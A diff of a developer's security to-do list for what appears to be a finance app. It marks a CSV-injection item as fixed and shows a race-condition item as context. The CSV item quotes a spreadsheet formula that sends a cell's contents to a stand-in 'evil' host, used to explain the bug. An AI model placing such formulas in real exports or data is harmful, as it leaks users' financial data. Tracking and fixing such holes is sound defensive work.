@@ -47,7 +47,7 @@ Found while testing #5.
 - **Trigger**: double-click "Confirm", or open two tabs. Both requests see `due_at !== null` and both call `createTransactionAndAdvance()`. The schedule moves forward twice and two transactions are saved.
 - **Fix**: inside a transaction, `lockForUpdate()` the row again, check `due_at` and `next_on` again, then create. Or do a conditional update (`where id = ? and next_on = ?`) and only create the transaction if it changed a row. Disable the button while the request is running too.
 
-### [ ] 6. Spreadsheet formulas in exported CSVs (CSV injection)
+### [x] 6. Spreadsheet formulas in exported CSVs (CSV injection)
 
 - **Where**: `ExportController::download()`.
 - **Trigger**: a description, account, category or tag name that starts with `=`, `+`, `-`, `@`, a tab or a carriage return is written as is. Imported bank statements carry merchant text you don't control, so a row like `=HYPERLINK("http://evil/?"&A1,"x")` can run when the export is opened in Excel or Sheets.
